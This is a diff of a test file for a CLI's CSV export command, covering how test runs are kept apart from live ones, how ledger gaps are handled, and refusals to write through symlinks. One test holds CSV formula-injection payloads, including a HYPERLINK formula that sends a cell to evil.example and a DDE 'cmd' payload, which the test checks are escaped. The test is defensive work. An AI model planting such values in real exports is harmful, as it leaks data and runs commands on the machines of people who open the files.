@@ -1,5 +1,5 @@
 import { afterEach, expect, test } from "bun:test";
-import { existsSync, mkdirSync, readdirSync, readFileSync, rmSync, writeFileSync } from "node:fs";
+import { appendFileSync, existsSync, mkdirSync, readdirSync, readFileSync, rmSync, symlinkSync, utimesSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { advance } from "../src/core/engine.ts";
 import { decideGate, isGateApproved } from "../src/core/gates.ts";
@@ -140,7 +140,7 @@ async function exportsLive(ref: PlayRef, built: BuildRecord): Promise<void> {
   const cells = () => parseCsv(readFileSync(file, "utf8"));
 
   const r = exportResults(t.f, ref);
-  expect(r).toMatchObject({ path: file, rows: live.length, columns: ["domain", "status", "buyers"], withoutResult: 0, unnamed: 0, missing: [] });
+  expect(r).toMatchObject({ path: file, rows: live.length, columns: ["domain", "status", "buyers"], withoutResult: 0, unknown: 0, missing: [] });
   expect(r.tests).toBeGreaterThan(0);
   expect(readmeColumns(readFileSync(join(dir, "deliverables", "README.md"), "utf8"))).toEqual(r.columns);
   expect(cells()[0]).toEqual(r.columns);
@@ -150,11 +150,11 @@ async function exportsLive(ref: PlayRef, built: BuildRecord): Promise<void> {
 
   const marked = exportResults(t.f, ref, { testRuns: true });
   expect(marked.columns).toEqual(["greenware_test_run", ...r.columns]);
-  expect(cells().filter((row) => row[0] === "no")).toHaveLength(live.length);
-  expect(cells().filter((row) => row[0] === "yes")).toHaveLength(r.tests);
+  const all = parseCsv(readFileSync(marked.path, "utf8"));
+  expect(["no", "yes", "unknown"].map((x) => all.filter((row) => row[0] === x).length)).toEqual([live.length, r.tests, 0]);
 
   const cli = Bun.spawnSync([process.execPath, join(PACKAGE_ROOT, "src", "cli", "main.ts"), "export", "acme/lookalikes-csv"], { env: { ...process.env, GW_HOME: t.f.root, GW_NO_UPDATE_CHECK: "1", NO_COLOR: "1" } });
-  expect(cli.stdout.toString()).toContain(`${live.length} rows: domain, status, buyers\n  ${marked.tests} test runs left out (--test-runs adds them, marked)`);
+  expect(cli.stdout.toString()).toContain(`${live.length} rows: domain, status, buyers\n  ${marked.tests} test runs left out (--test-runs writes them too, marked, to results-with-tests.csv)`);
 }
 
 test("a play on a twin workspace without Audiences runs idea → done: CSV source, factory suppression code node, run export", async () => {
@@ -298,6 +298,10 @@ test("Build records an opt-out step whose code Clay doesn't show as not known, a
   expect((await advance(t.f, ref, { runner })).status).toBe("done");
 }, 60_000);
 
+const PUBLISH = ["workflows", "publish", "wf_9", "--no-launch-sequences", "--name", "greenware p1"];
+/** One line of the client's ledger: a call this play made that went well, unless it says otherwise. */
+const line = (e: object) => `${JSON.stringify({ ts: "2026-12-08T09:00:00.000Z", play: "acme/p1", stage: "verify", mode: "live", class: "spend", exitCode: 0, denied: null, ...e })}\n`;
+const TEST_RUN = ["workflows", "test-data", "run", "wf_9", "--rows", "r_1"];
 /** A built play with a result step, whose Clay lists these runs and answers `export` with the rest of the shell case. */
 function exporting(runs: { runId: string; createdAt: string }[], answer: string, published = "2026-12-01T00:00:00.000Z"): { ref: PlayRef; dir: string; calls: () => string[] } {
   t = tempFactory();
@@ -306,7 +310,10 @@ function exporting(runs: { runId: string; createdAt: string }[], answer: string,
   const dir = playDir(t.f, ref);
   writeFileSync(join(dir, "build.json"), JSON.stringify({ workflowId: "wf_9", workflowName: "x", triggerIds: ["trg_1"], nodes: [{ id: "nd_res", name: "[GREENWARE] result", nodeType: "code" }] }));
   writeFileSync(join(dir, "snapshot.json"), JSON.stringify(signRecord(t.f.root, { play: "acme/p1", workflowId: "wf_9", snapshotId: "snap_1", takenAt: "now", estimatedCredits: null, draftNodes: { nd_res: { name: "[GREENWARE] result", hash: "h" }, nd_raw: { name: "Look up person", hash: "h" } } })));
-  if (published) writeFileSync(join(dir, "published.json"), JSON.stringify({ workflowId: "wf_9", publishedAt: published }));
+  if (published) {
+    writeFileSync(join(dir, "published.json"), JSON.stringify({ workflowId: "wf_9", publishedAt: published }));
+    writeFileSync(ledgerPath(t.f, "acme"), line({ ts: published, stage: "publish", args: PUBLISH, class: "gated" }));
+  }
   writeFileSync(join(t.f.root, "runs.json"), JSON.stringify({ data: runs, workspace: { id: "ws_demo" } }));
   // The fake Clay writes the CSV where --output says, like the real CLI with --wait.
   process.env.GW_CLAY_BIN = fakeClayBin(t.f.root, `  "workflows runs") if [ "$3" = list ]; then cat "${join(t.f.root, "runs.json")}"; exit 0; fi; out=""; prev=""; for a in "$@"; do [ "$prev" = "--output" ] && out="$a"; prev="$a"; done; ${answer};;`);
@@ -321,17 +328,19 @@ test("gw export writes one column per result field, from the live runs only, and
     `${file("Any header Clay likes,nd_res", 'x,"{""domain"":""acme.com"",""brief"":""Left, twice"",""people"":[1]}"', "y,")}; ${say("finished")}`);
   mkdirSync(join(dir, "deliverables"), { recursive: true });
   writeFileSync(join(dir, "deliverables", "README.md"), "Columns of `deliverables/results.csv`: `domain`, `brief`, `owner`.\n");
-  // A test through gw is a test whenever it was made. One whose answer never named its runs may be any of them.
-  const call = (args: string[], started: string[] | null) => `${JSON.stringify({ ts: "2026-12-08T09:00:00.000Z", play: "acme/p1", stage: "human", mode: "live", args, class: "spend", exitCode: 0, started })}\n`;
-  writeFileSync(ledgerPath(t.f, "acme"), call(["workflows", "nodes", "test", "wf_9", "nd_res"], ["wfr_3"]) + call(["workflows", "test-data", "run", "wf_9", "--rows", "r_1"], null) + call(["workflows", "triggers", "csv", "run", "trg_1"], ["wfr_2"]));
+  // A test through gw is a test whenever it was made.
+  appendFileSync(ledgerPath(t.f, "acme"), line({ stage: "human", args: ["workflows", "nodes", "test", "wf_9", "nd_res"], started: ["wfr_3"] }) + line({ stage: "human", args: ["workflows", "triggers", "csv", "run", "trg_1"], started: ["wfr_2"] }));
   const r = exportResults(t.f, ref);
-  expect(r).toEqual({ path: join(dir, "deliverables", "results.csv"), workflowId: "wf_9", nodeId: "nd_res", rows: 1, columns: ["domain", "brief", "people"], tests: 2, withoutResult: 1, unnamed: 1, missing: ["owner"] });
+  expect(r).toEqual({ path: join(dir, "deliverables", "results.csv"), workflowId: "wf_9", nodeId: "nd_res", rows: 1, columns: ["domain", "brief", "people"], tests: 2, unknown: 0, withoutResult: 1, missing: ["owner"] });
   expect(readFileSync(r.path, "utf8")).toBe('"domain","brief","people"\r\n"acme.com","Left, twice","[1]"\r\n');
   // The runs are named one by one: Clay refuses --run-id beside any filter, and its file doesn't say which run a row is.
   expect(calls()).toEqual([expect.stringMatching(/^workflows runs export start wf_9 --node nd_res --run-id wfr_2 --run-id wfr_1 --wait 240 --output \S+$/)]);
   // With the tests asked for, each row says whether it is one.
-  expect(exportResults(t.f, ref, { testRuns: true })).toMatchObject({ rows: 2, columns: ["greenware_test_run", "domain", "brief", "people"], withoutResult: 2 });
-  expect(readFileSync(r.path, "utf8")).toBe('"greenware_test_run","domain","brief","people"\r\n"no","acme.com","Left, twice","[1]"\r\n"yes","acme.com","Left, twice","[1]"\r\n');
+  const all = exportResults(t.f, ref, { testRuns: true });
+  expect(all).toMatchObject({ path: join(dir, "deliverables", "results-with-tests.csv"), rows: 2, columns: ["greenware_test_run", "domain", "brief", "people"], withoutResult: 2 });
+  // The client's file is left as it was.
+  expect(readFileSync(r.path, "utf8")).toBe('"domain","brief","people"\r\n"acme.com","Left, twice","[1]"\r\n');
+  expect(readFileSync(all.path, "utf8")).toBe('"greenware_test_run","domain","brief","people"\r\n"no","acme.com","Left, twice","[1]"\r\n"yes","acme.com","Left, twice","[1]"\r\n');
   // A workflow that writes elsewhere has nothing to export.
   writeFileSync(join(dir, "build.json"), JSON.stringify({ workflowId: "wf_9", workflowName: "x", triggerIds: ["trg_1"], nodes: [{ id: "n1", name: "Write to Audiences", nodeType: "tool" }] }));
   expect(() => exportResults(t.f, ref)).toThrow('no "[GREENWARE] result" node');
@@ -357,6 +366,101 @@ test("gw export writes nothing when it can't vouch for the file", () => {
   const unpublished = exporting([live("wfr_1")], say("finished"), "");
   expect(() => exportResults(t.f, unpublished.ref)).toThrow(/isn't published, so it has no live runs\. No CSV was written\. Its 1 completed test run was left out/);
   expect(existsSync(join(t.f.root, "clay-calls.txt")) ? unpublished.calls() : []).toEqual([]);
+});
+
+const LIVE = ["wfr_2", "wfr_1"].map(live);
+const row = (value: object) => `"${JSON.stringify(value).replaceAll('"', '""')}"`;
+const results = (...rows: object[]) => `${file("nd_res", ...rows.map(row))}; ${say("finished")}`;
+
+test("no value or column name in results.csv runs as a formula when somebody opens it; a table import keeps every value", () => {
+  const text = { name: '=HYPERLINK("https://evil.example/?x="&A1,"Acme")', plus: "+1+cmd|' /C calc'!A0", minus: "-2+3+cmd", at: "@SUM(1)", tab: "\t=1", cr: "\r=1", wide: "\uFF1D1+1", "=header": "x" };
+  const plain = { n: -12.5, digits: "-12.5", phone: "+1 (415) 555-0100", word: "a=b", list: ["=1"], none: null };
+  // The shell's printf would read a backslash or a quote: the file is written here, and Clay copies it.
+  const { ref } = exporting([live("wfr_1")], `cp "$GW_EXPORT_FILE" "$out"; ${say("finished")}`);
+  process.env.GW_EXPORT_FILE = join(t.f.root, "clay.csv");
+  try {
+    writeFileSync(process.env.GW_EXPORT_FILE, `nd_res\n${row({ ...text, ...plain })}\n`);
+    const [head, cells] = parseCsv(readFileSync(exportResults(t.f, ref).path, "utf8")) as [string[], string[]];
+    expect(cells).toEqual([...Object.values(text).slice(0, -1).map((v) => `'${v}`), "x", "-12.5", "-12.5", "+1 (415) 555-0100", "a=b", '["=1"]', ""]);
+    expect(head.slice(6, 9)).toEqual(["wide", "'=header", "n"]);
+  } finally {
+    delete process.env.GW_EXPORT_FILE;
+  }
+});
+
+test("a run that may be a test is never exported as a live one: no plain file, and the command that marks it", () => {
+  const cell = { domain: "acme.com" };
+  const publish = line({ ts: "2026-12-01T00:00:00.000Z", stage: "publish", args: PUBLISH, class: "gated" });
+  const cases: [string, string | null, RegExp, string[]][] = [
+    ["a line cut short", `${publish}{"ts":"2026-12-08T09:00:00.000Z","play":"acme/p1","sta\n`, /line 2 of clients\/acme\/ledger\.jsonl can't be read/, ["unknown", "unknown"]],
+    ["an older gw, which wrote no started", publish + line({ args: TEST_RUN }), /a test started around 2026-12-08 09:00 UTC never named its runs/, ["unknown", "unknown"]],
+    ["Clay didn't say", publish + line({ args: TEST_RUN, started: null }), /never named its runs/, ["unknown", "unknown"]],
+    ["a test cut off", `${publish}${JSON.stringify({ phase: "started", callId: "c1", ts: "2026-12-08T09:00:00.000Z", play: "acme/p1", stage: "verify", mode: "live", args: TEST_RUN, class: "spend", pid: 1, host: "gone", deadline: "2026-12-08T09:05:00.000Z" })}\n`, /never named its runs/, ["unknown", "unknown"]],
+    ["no ledger, as in a cloned factory", null, /has no record of the publish, as in a copy of the factory/, ["unknown", "unknown"]],
+    ["a ledger begun after the publish", line({ args: TEST_RUN, started: ["wfr_1"] }), /has no record of the publish/, ["unknown", "yes"]],
+  ];
+  for (const [name, ledger, why, marks] of cases) {
+    const { ref, dir, calls } = exporting(LIVE, `case "$*" in *wfr_2*wfr_1*) ${results(cell, cell)};; *) ${results(cell)};; esac`);
+    if (ledger === null) rmSync(ledgerPath(t.f, "acme"));
+    else writeFileSync(ledgerPath(t.f, "acme"), ledger);
+    const refused = () => exportResults(t.f, ref);
+    expect(refused, name).toThrow(why);
+    expect(refused, name).toThrow(/Greenware can't tell test runs from live ones for \d of the \d completed runs? since acme\/p1 went live: .*No CSV was written\. .*marked "unknown" in greenware_test_run: gw export acme\/p1 --test-runs$/);
+    expect(existsSync(join(dir, "deliverables")), name).toBe(false);
+    expect(existsSync(join(t.f.root, "clay-calls.txt")) ? calls() : [], name).toEqual([]);
+    const r = exportResults(t.f, ref, { testRuns: true });
+    expect(parseCsv(readFileSync(r.path, "utf8")).slice(1).map((x) => x[0]), name).toEqual(marks);
+    expect(r.unknown, name).toBe(marks.filter((m) => m === "unknown").length);
+    t.cleanup();
+  }
+  // A gap elsewhere in time says nothing about these runs, and neither does a test Clay refused.
+  const { ref } = exporting(LIVE, results(cell, cell));
+  appendFileSync(ledgerPath(t.f, "acme"), line({ ts: "2026-12-03T09:00:00.000Z", args: TEST_RUN, started: null }) + line({ args: TEST_RUN, exitCode: 77, denied: "no" }) + line({ args: TEST_RUN, started: [] }));
+  expect(exportResults(t.f, ref)).toMatchObject({ rows: 2, tests: 0, unknown: 0 });
+});
+
+test("after a Publish that was cut off, a run from before it was found live isn't left out as a test", () => {
+  const cell = { domain: "acme.com" };
+  // Live from 1 December. The publish was only recorded on the 10th, so the run of the 8th came before that.
+  const found = "2026-12-10T00:00:00.000Z";
+  const { ref, dir } = exporting([live("wfr_1"), { runId: "wfr_0", createdAt: "2026-11-30T09:00:00.000Z" }], results(cell), found);
+  writeFileSync(join(dir, "published.json"), JSON.stringify({ workflowId: "wf_9", publishedAt: found, recoveredAfterInterruption: true }));
+  // The publish call was answered, and gw stopped before it saved the record: its own time counts.
+  writeFileSync(ledgerPath(t.f, "acme"), line({ ts: "2026-12-01T00:00:00.000Z", stage: "publish", args: PUBLISH, class: "gated" }));
+  expect(exportResults(t.f, ref)).toMatchObject({ rows: 1, tests: 1, unknown: 0 });
+  // Cut off before the answer: live at some time between the two.
+  writeFileSync(ledgerPath(t.f, "acme"), `${JSON.stringify({ phase: "started", callId: "c1", ts: "2026-12-01T00:00:00.000Z", play: "acme/p1", stage: "publish", mode: "live", args: PUBLISH, class: "gated", pid: 1, host: "gone", deadline: "2026-12-01T00:05:00.000Z" })}\n`);
+  expect(() => exportResults(t.f, ref)).toThrow(/for 1 of the 1 completed run since acme\/p1 went live: it isn't recorded when exactly the workflow went live/);
+  // No record of it at all: neither run is called a test.
+  rmSync(ledgerPath(t.f, "acme"));
+  expect(() => exportResults(t.f, ref)).toThrow(/for 2 of the 2 completed runs/);
+});
+
+test("gw export is a person's, writes into no linked folder, and keeps its mark and the older file apart", () => {
+  const { ref, dir, calls } = exporting([live("wfr_1")], results({ domain: "acme.com", Greenware_Test_Run: "no" }));
+  for (const name of ["GW_STAGE", "GW_PLAY", "GW_STAGE_PROOF"]) {
+    process.env[name] = "x";
+    try {
+      expect(() => exportResults(t.f, ref), name).toThrow(/a person runs it, outside a play stage/);
+    } finally {
+      delete process.env[name];
+    }
+  }
+  const elsewhere = join(t.f.root, "elsewhere");
+  mkdirSync(elsewhere);
+  symlinkSync(elsewhere, join(dir, "deliverables"));
+  expect(() => exportResults(t.f, ref)).toThrow(/deliverables is a link, so the results would land wherever it points/);
+  rmSync(join(dir, "deliverables"));
+  expect(existsSync(join(t.f.root, "clay-calls.txt")) ? calls() : []).toEqual([]);
+  // A result can't bring its own mark, in either file.
+  for (const testRuns of [false, true]) expect(() => exportResults(t.f, ref, { testRuns })).toThrow(/has a field named "Greenware_Test_Run", the name of the column that marks test runs\. No CSV was written: rename the field in "\[GREENWARE\] result"\.$/);
+  // The file of an earlier export is named, so nobody takes it for this one's.
+  const old = join(dir, "deliverables", "results.csv");
+  writeFileSync(old, "older");
+  utimesSync(old, new Date("2026-12-02T10:30:00.000Z"), new Date("2026-12-02T10:30:00.000Z"));
+  expect(() => exportResults(t.f, ref)).toThrow("The older results.csv is still there, from 2026-12-02 10:30 UTC.");
+  expect(() => exportResults(t.f, ref, { testRuns: true })).not.toThrow("still there");
+  expect(readFileSync(old, "utf8")).toBe("older");
 });
 
 test("gw export reads the workflow the engine signed, and refuses when build.json names another one (ORCHID-799)", () => {
